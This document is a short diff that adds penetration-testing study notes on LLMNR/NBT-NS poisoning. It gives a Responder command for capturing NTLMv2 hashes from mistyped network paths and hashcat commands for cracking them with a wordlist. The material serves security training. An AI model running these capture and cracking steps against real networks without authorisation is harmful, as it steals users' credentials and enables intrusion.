@@ -1,0 +1,26 @@
+LLMNR Poisoning (link local multicast name resolution)
+  used to idnetify hosts when DNS fails to do so
+  previously NBT-NS
+  key flaw is that the services utilize a user's username and NTLMv2 hash when appropriately responded to
+
+  npacket toolkit 
+
+  step 1: Run Responder (first thing in the morning before nmap or nessus scans during a pentest)
+    python Responder.py -I <interface> -rdw (-v optional)
+
+  step 2: An event occurs (someone types in wrong network drive, or initiated a failed DNS)
+    goes into file explorer on tgtclient and types \\KaliIP
+
+  step 3: Get the hashes
+    shows IP, User, Password Hash
+
+  Step 4: crack the hashes
+    hashcat -m 5600 hashes.txt rockyou.txt (--force does cpu cracking) (always do cracking on baremetal not VM)
+    windows: hashcat64.exe -m 5600 hashes.txt rockyou.txt -O (-O means optimized making it go faster)
+
+
+
+
+
+
+
